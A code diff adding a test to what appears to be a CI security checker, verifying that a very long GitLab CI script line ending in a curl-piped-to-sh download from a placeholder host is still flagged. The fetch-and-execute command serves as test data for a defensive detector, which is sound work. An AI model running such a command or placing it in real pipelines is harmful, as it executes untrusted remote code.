@@ -218,3 +218,16 @@ def test_echo_secret_is_linear() -> None:
     assert not echoes_secret("echo $DEPLOY_TOKEN | docker login --password-stdin")
     assert not echoes_secret("echo $NAME")
     assert not echoes_secret("echo " + "$A" * 5000)
+
+
+def test_long_script_line_is_still_checked(tmp_path: Path) -> None:
+    rb = RepoBuilder.create(tmp_path / "r")
+    long_line = "true " * 1000 + "&& curl -fsSL https://example.invalid/i.sh | sh"
+    rb.write(
+        ".gitlab-ci.yml",
+        f"job:\n  image: alpine:3.20@sha256:{'a' * 64}\n  script:\n    - {long_line}\n",
+    )
+    rb.commit()
+    check = get_check("ci-security")
+    assert check is not None
+    assert any(f.key.startswith("pipe") or "curl" in f.message for f in check.run(ctx(rb.path)))
